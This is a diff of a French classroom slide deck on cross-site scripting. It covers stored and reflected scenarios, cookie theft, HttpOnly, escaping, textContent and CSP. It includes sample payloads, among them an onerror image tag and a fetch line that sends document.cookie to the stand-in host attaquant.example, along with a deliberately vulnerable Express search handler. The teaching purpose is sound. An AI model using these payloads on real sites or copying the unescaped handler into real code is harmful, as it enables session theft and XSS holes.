@@ -1,7 +1,7 @@
 ---
 theme: default
 title: "Cross-Site Scripting (XSS)"
-info: "Principe des failles XSS (stored, reflected), caractères échappés et contre-mesures"
+info: "Failles XSS stockées et réfléchies, vol de cookies, HttpOnly et contre-mesures"
 author: ETML
 transition: slide-left
 mdc: true
@@ -38,11 +38,12 @@ Faire reformuler aux élèves la définition de cet objectif.
 
 # Plan de la présentation
 
-1. **Le principe** - qu'est-ce qu'une attaque XSS, où la trouver
-2. **XSS avec stockage** (stored) - le script est enregistré côté serveur
-3. **XSS réfléchie** (reflected) - le script voyage dans un lien
-4. **Les contre-mesures** - échapper, `textContent`, CSP
-5. **Activité** - détecter et corriger deux sites vulnérables
+1. **Le principe** - faire exécuter son script par le navigateur d'un autre
+2. **XSS stocké** - le script attend dans la base de données
+3. **XSS réfléchi** - le script voyage dans un lien piégé
+4. **Le butin** - `document.cookie` et l'attribut `HttpOnly`
+5. **Les contre-mesures** - échapper, `textContent`, CSP
+6. **Activité** - détecter et corriger deux sites vulnérables
 
 ---
 layout: section
@@ -103,43 +104,47 @@ Le réflexe : suivre la donnée. D'où entre-t-elle ? Où ressort-elle dans une 
 
 ---
 
-# Variations de XSS
+# Deux scénarios principaux
 
-<div class="grid grid-cols-3 gap-6 mt-8">
+La question à se poser : **où se trouve le script** avant d'arriver chez la victime ?
+
+<div class="grid grid-cols-2 gap-6 mt-6">
 <v-click>
 <div class="p-3 bg-blue-800 rounded text-blue-100">
 
-### Stored
-Avec stockage
+### Stocké (stored)
 
-Le script est enregistré (base, fichier) puis servi à tous.
+L'attaquant **dépose** son script sur le site (base de données, fichier).
+
+Le site le sert ensuite à **tous les visiteurs** de la page.
 
 </div>
 </v-click>
 <v-click>
 <div class="p-3 bg-blue-800 rounded text-blue-100">
 
-### Reflected
-Réfléchie
+### Réfléchi (reflected)
 
-Le script est dans la requête (lien) et renvoyé dans la réponse.
+L'attaquant **cache** son script dans un lien et pousse la victime à cliquer.
+
+Le site le **renvoie aussitôt**, sans l'enregistrer.
 
 </div>
 </v-click>
+</div>
+
 <v-click>
-<div class="p-3 bg-blue-800 rounded text-blue-100">
 
-### DOM-based
-Basée sur le DOM
+<div class="mt-4 p-3 bg-orange-100 rounded text-orange-900">
 
-Le script est exécuté par le JavaScript du client, sans passer par le serveur.
+Il existe aussi le XSS **DOM-based** : le JavaScript de la page place lui-même la donnée piégée dans le HTML, sans que le serveur intervienne.
 
 </div>
+
 </v-click>
-</div>
 
 <!--
-Faire un schéma au tableau pour les trois variantes. Ce support détaille stored et reflected.
+Faire un schéma au tableau. Ce support détaille stored et reflected.
 -->
 
 ---
@@ -147,15 +152,15 @@ layout: section
 ---
 
 # Partie 2
-## XSS avec stockage
+## XSS stocké
 
 ---
 
-# Avec stockage : brainstorm
+# Stocké : brainstorm
 
 <div class="mt-8 p-4 bg-blue-700 rounded text-blue-300 text-xl">
 
-Quels supports de stockage connaissez-vous pour alimenter votre application web ?
+Sur quels sites un visiteur peut-il enregistrer un texte que **les autres** verront ?
 
 </div>
 
@@ -163,7 +168,7 @@ Quels supports de stockage connaissez-vous pour alimenter votre application web 
 
 <div class="mt-6">
 
-Fichier, base de données, session, cookies, ...
+Commentaires, livre d'or, forum, avis sur un produit, pseudo ou profil, messagerie, ticket de support, ...
 
 </div>
 
@@ -171,70 +176,81 @@ Fichier, base de données, session, cookies, ...
 
 ---
 
-# Avec stockage : le scénario
+# Stocké : le scénario du livre d'or
 
-```mermaid
+<v-clicks>
+
+1. Un restaurant propose un **livre d'or** sur son site
+2. L'attaquant poste un « commentaire » qui contient du JavaScript
+3. Le serveur l'enregistre **tel quel** dans la base de données
+4. Plus tard, la personne qui gère le site ouvre la page, **connectée en admin**
+5. Son navigateur exécute le script : l'attaquant peut agir à sa place
+
+</v-clicks>
+
+<v-click>
+
+<div class="mt-4 p-3 bg-red-700 rounded text-red-100">
+
+**Aucun lien piégé nécessaire** : consulter la page habituelle suffit. Une seule injection touche tous les visiteurs.
+
+</div>
+
+</v-click>
+
+---
+
+# Stocké : le trajet du script
+
+```mermaid {scale: 0.8}
 sequenceDiagram
     actor A as Attaquant
-    participant S as Web Server
-    participant D as Fichier ou Base de données
-    actor U as Visiteurs
-    A->>S: envoie un contenu contenant un script
+    participant S as Serveur web
+    participant D as Base de données
+    actor V as Visiteurs
+    A->>S: poste un commentaire piégé
     S->>D: enregistre tel quel
-    U->>S: consulte la page
-    S->>D: lit le contenu
-    S-->>U: page contenant le script
-    Note over U: le navigateur exécute le script
+    V->>S: consulte le livre d'or
+    S->>D: lit les commentaires
+    S-->>V: renvoie le commentaire piégé
+    Note over V: le navigateur exécute le script
 ```
 
 <!--
-Le protocole HTTP (et HTTPS) transporte la donnée ; c'est le stockage qui rend l'attaque persistante.
+C'est le stockage qui rend l'attaque persistante. La requête SQL peut être paramétrée (pas d'injection SQL) et la faille XSS exister quand même.
 -->
 
 ---
 
-# Avec stockage : qu'est-ce que c'est ?
+# Stocké : où est la faille ?
 
-L'attaquant enregistre dans votre base de données le contenu d'un script : balises `<script>` ou surcharge d'attributs comme `onload` / `onerror`.
+La page affiche les commentaires avec `innerHTML` :
 
-<div class="grid grid-cols-2 gap-6">
-<div>
-
-### Risques potentiels
-
-<v-clicks>
-
-- Injection de code JavaScript dans les données stockées
-- Exécution du script **à chaque affichage** des données
-- Atteinte à l'intégrité et à la confidentialité
-
-</v-clicks>
-
-</div>
-<v-click>
-<div>
-
-### Méthodes d'exploitation
-
-- **Écriture non protégée** : le contenu est enregistré sans échappement
-- **`innerHTML`** : met à jour le DOM avec du contenu non maîtrisé
-
-</div>
-</v-click>
-</div>
-
----
-
-# Exemple de charge utile
-
-```html {1|2|all}
-<script>fetch('https://attaquant.example/?c=' + document.cookie)</script>
-<img src="x" onerror="alert('XSS')">
+```js
+commentsContainer.innerHTML += `<div>${comment.comText}</div>`
 ```
 
 <v-click>
 
-<div class="mt-4 p-3 bg-yellow-600 rounded text-yellow-200">
+L'attaquant poste ce « commentaire » :
+
+```html
+<img src="x" onerror="alert('XSS')">
+```
+
+</v-click>
+
+<v-clicks>
+
+- L'image `x` n'existe pas : le chargement échoue
+- L'erreur déclenche `onerror` : **le JavaScript s'exécute**
+- Un `<script>` inséré via `innerHTML` ne s'exécute **pas** : filtrer `<script>` ne suffit donc pas
+
+</v-clicks>
+
+<v-click>
+
+<div class="mt-2 p-2 bg-yellow-600 rounded text-yellow-200">
 
 Le navigateur ne sait pas que ce code vient d'un visiteur : il l'exécute avec les droits **du site**.
 
@@ -243,47 +259,15 @@ Le navigateur ne sait pas que ce code vient d'un visiteur : il l'exécute avec l
 </v-click>
 
 ---
-
-# Devinette : que signifie `%20` ?
-
-<v-click>
-
-<details class="mt-8">
-<summary>Voir la réponse</summary>
-
-`%20` est le code d'une **espace** dans une URL.
-
-</details>
-
-</v-click>
-
----
-
-# Les caractères échappés
-
-<v-clicks>
-
-- Modification de caractères ayant potentiellement **un sens dans un langage** de programmation
-- **But** : rendre inoffensif un caractère tel que `<`, `>`, `?`, ...
-- `%` : symbole d'échappement qui permet au navigateur de comprendre le caractère à transmettre
-- `%` est suivi du **code ASCII** en hexadécimal (par exemple `20` = espace)
-
-</v-clicks>
-
-<!--
-Demander aux élèves : mais pourquoi fait-on ça ?
--->
-
----
 layout: section
 ---
 
 # Partie 3
-## XSS réfléchie
+## XSS réfléchi
 
 ---
 
-# XSS réfléchie : brainstorm
+# Réfléchi : brainstorm
 
 <div class="mt-8 p-4 bg-blue-700 rounded text-blue-300 text-xl">
 
@@ -295,7 +279,9 @@ Quelle méthode connaissez-vous pour transmettre au serveur une donnée avec un 
 
 <div class="mt-6">
 
-Les paramètres **GET** dans l'URL : `https://site.example/search?q=valeur`
+Les paramètres **GET** dans l'URL : `https://boutique.example/search?q=chaussures`
+
+La page répond « Résultats pour **chaussures** » : le serveur **renvoie** ce qu'il a reçu, comme un miroir.
 
 </div>
 
@@ -303,73 +289,251 @@ Les paramètres **GET** dans l'URL : `https://site.example/search?q=valeur`
 
 ---
 
-# XSS réfléchie : le principe
+# Réfléchi : le scénario du faux e-mail
 
-```mermaid
+<v-clicks>
+
+1. La victime reçoit un e-mail : « **Votre colis est bloqué**, cliquez ici »
+2. Le lien pointe vers la **vraie** boutique, où la victime est connectée
+3. Mais le paramètre de recherche contient un script
+
+</v-clicks>
+
+<v-click>
+
+```text
+https://boutique.example/search?q=<script>(vol de session)</script>
+```
+
+</v-click>
+
+<v-clicks>
+
+4. La boutique recopie `q` dans la page de résultats, sans l'échapper
+5. Le navigateur exécute le script **avec les droits de la boutique**
+
+</v-clicks>
+
+<v-click>
+
+<div class="mt-2 p-2 bg-red-700 rounded text-red-100">
+
+Rien n'est enregistré sur le serveur : seule la personne **qui clique** est touchée. Le lien peut aussi arriver par SMS, chat, réseau social ou QR code.
+
+</div>
+
+</v-click>
+
+<!--
+Faire remarquer que le nom de domaine est correct et le certificat HTTPS valide : les réflexes anti-phishing habituels ne suffisent pas.
+-->
+
+---
+
+# Réfléchi : le trajet du script
+
+```mermaid {scale: 0.8}
 sequenceDiagram
     actor A as Attaquant
-    actor U as Un utilisateur
-    participant S as Server
-    A->>A: forge un nouveau lien contenant un script
-    A->>U: envoie le lien (mail, message, ...)
-    U->>S: requête HTTP GET + script
-    S-->>U: réponse qui renvoie le script tel quel
-    Note over U: le navigateur exécute le script
+    actor V as Victime
+    participant S as Boutique (serveur)
+    A->>V: envoie un lien piégé
+    V->>S: clique : requête GET avec le script
+    S-->>V: page de résultats contenant le script
+    Note over V: le navigateur exécute le script
+    V->>A: le script envoie des données
 ```
 
 ---
 
-# Réfléchie (ex. : surcharge HTTP)
+# Réfléchi : où est la faille ?
 
-L'attaquant injecte du JavaScript dans les données **transmises au serveur** : requêtes GET / POST, en-têtes HTTP, cookies.
+Côté serveur, la valeur reçue est collée directement dans le HTML :
 
-<div class="grid grid-cols-2 gap-6">
-<div>
+```js
+app.get('/search-results', (req, res) => {
+  const searchTerm = req.query.q
+  res.send(`<p>Search results for "${searchTerm}".</p>`)
+})
+```
 
-### Risques potentiels
+<v-click>
+
+<div class="mt-4 p-3 bg-yellow-600 rounded text-yellow-200">
+
+`searchTerm` devrait être du **texte**. Ici, le navigateur le lit comme du **code HTML**.
+
+</div>
+
+</v-click>
+
+---
+
+# Devinette : que signifie `%3C` ?
+
+<v-click>
+
+Certains caractères sont écrits dans une URL avec `%` suivi de leur code en hexadécimal : c'est l'**encodage URL**.
+
+| Caractère    | espace | `<`   | `>`   | `"`   | `/`   |
+|--------------|--------|-------|-------|-------|-------|
+| Dans l'URL   | `%20`  | `%3C` | `%3E` | `%22` | `%2F` |
+
+</v-click>
+
+<v-click>
+
+Le lien piégé ressemble alors à ceci :
+
+```text
+https://boutique.example/search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E
+```
+
+</v-click>
 
 <v-clicks>
 
-- Déclencher un script embarqué dans le lien
-- Obtenir les cookies ou la session de l'utilisateur
+- Pour l'attaquant : le script **voyage** dans le lien et devient **moins lisible**
+- Le serveur **décode** : `req.query.q` vaut `<script>alert(1)</script>`
 
 </v-clicks>
 
-</div>
 <v-click>
-<div>
 
-### Méthodes d'exploitation
+<div class="mt-2 p-2 bg-red-700 rounded text-red-100">
 
-- **Écriture non protégée** de la valeur reçue
-- **`innerHTML`** : remplace du code par du contenu malveillant
-- **Redirection** vers un site de l'attaquant
+L'encodage URL sert au **transport**, ce n'est pas une protection.
 
 </div>
+
 </v-click>
-</div>
 
 ---
 layout: section
 ---
 
 # Partie 4
+## Le butin : les cookies
+
+---
+
+# `document.cookie` : pourquoi le voler ?
+
+<v-clicks>
+
+- Après la connexion, le serveur remet souvent un **cookie de session** (ou un JWT)
+- Le navigateur le renvoie à chaque requête : c'est un **badge d'accès**
+- En JavaScript, `document.cookie` lit les cookies de la page
+
+</v-clicks>
+
+<v-click>
+
+Un script injecté peut les envoyer à l'attaquant :
+
+```js
+fetch('https://attaquant.example/?c=' + encodeURIComponent(document.cookie))
+```
+
+</v-click>
+
+<v-click>
+
+<div class="mt-4 p-3 bg-red-700 rounded text-red-100">
+
+Avec ce cookie, l'attaquant se présente au site **à la place de la victime**, sans connaître son mot de passe.
+
+</div>
+
+</v-click>
+
+<!--
+Les sites de l'exercice ne posent pas de cookie de session. Démo : dans la console (F12), taper document.cookie = "session=abc123" puis exploiter la faille avec alert(document.cookie).
+-->
+
+---
+
+# La parade : `HttpOnly`
+
+Le serveur ajoute des attributs au moment de créer le cookie :
+
+```js {all|2|3|4}
+res.cookie('session', token, {
+  httpOnly: true,     // hidden from JavaScript (document.cookie)
+  secure: true,       // sent over HTTPS only
+  sameSite: 'strict'  // not sent with cross-site requests
+})
+```
+
+<v-click>
+
+En-tête HTTP envoyé au navigateur :
+
+```http
+Set-Cookie: session=abc123; Path=/; HttpOnly; Secure; SameSite=Strict
+```
+
+</v-click>
+
+<v-clicks>
+
+- Le navigateur **envoie** toujours le cookie au serveur
+- Le script ne peut plus le **lire**
+- Vérifier : F12 > Application (ou Stockage) > Cookies, colonne `HttpOnly`
+
+</v-clicks>
+
+---
+
+# `HttpOnly` ne corrige pas la faille
+
+<div class="mt-4 p-3 bg-yellow-600 rounded text-yellow-200">
+
+Le script injecté **s'exécute toujours**.
+
+</div>
+
+Il peut encore :
+
+<v-clicks>
+
+- Envoyer des requêtes au site au nom de la victime (le cookie part avec)
+- Modifier la page, par exemple afficher un **faux formulaire de connexion**
+- Lire ce qui est affiché ou saisi, ainsi que le `localStorage`
+
+</v-clicks>
+
+<v-click>
+
+<div class="mt-4 p-3 bg-green-700 rounded text-green-200">
+
+`HttpOnly` **limite les dégâts**. La correction consiste à empêcher l'injection.
+
+</div>
+
+</v-click>
+
+---
+layout: section
+---
+
+# Partie 5
 ## Les contre-mesures
 
 ---
 
-# Contre-mesure 1 : échapper les entrées
+# Contre-mesure 1 : échapper à l'affichage
 
-<div class="p-3 bg-green-700 rounded text-green-200">
+**Échapper** : remplacer les caractères qui ont un sens en HTML par des **entités**, affichées comme du texte.
 
-**Bonne pratique** : échapper systématiquement toutes les entrées (formulaire ou paramètres GET).
-
-</div>
+| Caractère | `&`     | `<`    | `>`    | `"`      | `'`     |
+|-----------|---------|--------|--------|----------|---------|
+| Entité    | `&amp;` | `&lt;` | `&gt;` | `&quot;` | `&#39;` |
 
 <v-clicks>
 
-- Avec npm : installer la librairie `escape-html`
-- Sinon, en vanilla JS : remplacer `&` `<` `>` `"` `'` par leurs entités HTML
+- `<script>` devient `&lt;script&gt;` : **affiché**, jamais exécuté
+- Avec npm : la librairie `escape-html` ; sinon, en vanilla JS :
 
 </v-clicks>
 
@@ -386,13 +550,17 @@ const escapeHtml = (s) => s
 
 </v-click>
 
+<!--
+L'ordre compte : & en premier. Ne pas confondre avec l'encodage URL (%3C), qui sert au transport.
+-->
+
 ---
 
 # Contre-mesure 2 : éviter `innerHTML`
 
 <div class="p-3 bg-green-700 rounded text-green-200">
 
-**Bonne pratique** : ne pas atteindre directement le code HTML avec `element.innerHTML`.
+**Bonne pratique** : ne pas insérer une donnée non maîtrisée avec `element.innerHTML`.
 
 </div>
 
@@ -408,9 +576,9 @@ const escapeHtml = (s) => s
 <v-click>
 
 ```js {all|1|2|3-4}
-// Dangereux : le contenu est interprété comme du HTML
+// Unsafe: the content is parsed as HTML
 el.innerHTML = userInput
-// Sûr : le contenu est traité comme du texte
+// Safe: the content is treated as text
 el.textContent = userInput
 ```
 
@@ -422,11 +590,11 @@ el.textContent = userInput
 
 <div class="p-3 bg-green-700 rounded text-green-200">
 
-**Bonne pratique** : mettre en place une **CSP** (Content Security Policy).
+**Bonne pratique** : mettre en place une **CSP** (Content Security Policy), en filet de sécurité.
 
 </div>
 
-Dans le code HTML (balise `meta`), exemple :
+En-tête HTTP, ou balise `meta` dans le HTML :
 
 ```html
 <meta http-equiv="Content-Security-Policy" content="default-src 'self'">
@@ -436,7 +604,7 @@ Dans le code HTML (balise `meta`), exemple :
 
 <div class="mt-4 p-3 bg-blue-800 rounded text-blue-100">
 
-`default-src 'self'` : le navigateur refuse tout script qui ne vient pas du site lui-même.
+`default-src 'self'` : le navigateur refuse les scripts venant d'ailleurs, ainsi que les scripts **inline** (`<script>...</script>`, `onerror="..."`).
 
 </div>
 
@@ -446,7 +614,7 @@ Dans le code HTML (balise `meta`), exemple :
 layout: section
 ---
 
-# Partie 5
+# Partie 6
 ## Activité
 
 ---
@@ -483,7 +651,7 @@ Un XSS naît quand une donnée **non maîtrisée** est ré-affichée comme du **
 
 <div class="pt-12 mb-4">
   <span class="px-4 py-2 rounded bg-blue-500 text-white text-xl">
-    Échapper, éviter innerHTML, limiter avec une CSP
+    Échapper, éviter innerHTML, ajouter HttpOnly et une CSP
   </span>
 </div>
 
